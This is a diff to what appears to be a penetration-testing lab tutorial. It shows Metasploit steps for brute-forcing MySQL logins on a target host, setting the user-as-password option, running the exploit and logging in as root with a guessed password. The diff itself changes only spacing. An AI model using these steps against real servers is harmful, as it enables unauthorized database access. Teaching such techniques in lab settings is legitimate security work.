@@ -11,7 +11,9 @@ Since we can see mysql is open on tcp port 3306, we're going to try to find an a
 ```
 search mysql
 ```
+
 ---
+
 Now that you've found and decided on a module, to use it type:
 ```
 use [paste scanner name here] 
@@ -25,8 +27,11 @@ Change USER_AS_PASS to "true"
 ```
 set user_as_pass true
 ```
+
 Now simply type _exploit_ and it should exploit this target
+
 ---
+
 Open a new terminal in kali and log in to the sql server:
 ```
 mysql -u root -ppassword -h ip-target1
